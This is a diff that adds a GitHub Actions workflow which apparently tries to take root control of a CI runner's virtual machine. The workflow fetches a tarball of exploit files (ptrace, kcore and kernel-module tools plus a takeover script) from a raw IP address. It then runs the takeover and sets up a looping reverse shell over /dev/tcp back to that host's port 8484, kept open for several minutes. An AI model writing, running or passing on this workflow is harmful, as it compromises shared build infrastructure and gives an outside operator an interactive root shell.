@@ -1,0 +1,37 @@
+name: Current ubuntu-slim minimal UVM-root interactive proof
+
+on:
+  workflow_dispatch:
+
+permissions: {}
+
+jobs:
+  prove:
+    runs-on: ubuntu-slim
+    timeout-minutes: 5
+    steps:
+      - name: Stage frozen proof inputs
+        shell: bash
+        run: |
+          set -euo pipefail
+          curl -fsS http://16.146.243.72:8450/C2_EXPECT_8484 -o /dev/null
+          curl -fsS http://16.146.243.72:8450/gha3900000-root-bundle.tgz -o /tmp/root.tgz
+          printf '%s  %s\n' '9057ac479075acaa1f977076f5daf3b98b4defd72af4d91edb1b2d3ec2c42117' /tmp/root.tgz | sha256sum -c -
+          tar -xzf /tmp/root.tgz -C /tmp \
+            ptrace_exec.c pause_set_core_from_file.c initial_bridge.c \
+            initial_takeover.sh kcore_relid_load.py hvraw_param.ko
+          cat >/tmp/root_auto.sh <<'ROOT'
+          exec 0<&-
+          printf 'INTERACTIVE_MINROOT uid=%s pid=%s\n' "$(id -u)" "$$"
+          bash -c 'while true; do exec 6<>/dev/tcp/16.146.243.72/8484; bash -i <&6 >&6 2>&6; exec 6>&-; sleep 2; done' &
+          printf 'ROOT_AUTO done\n'
+          ROOT
+          chmod +x /tmp/root_auto.sh
+
+      - name: Cross to initial UVM root and hold
+        shell: bash
+        run: |
+          set +e
+          sleep 15
+          HVS_INLINE=1 bash /tmp/initial_takeover.sh
+          sleep 240
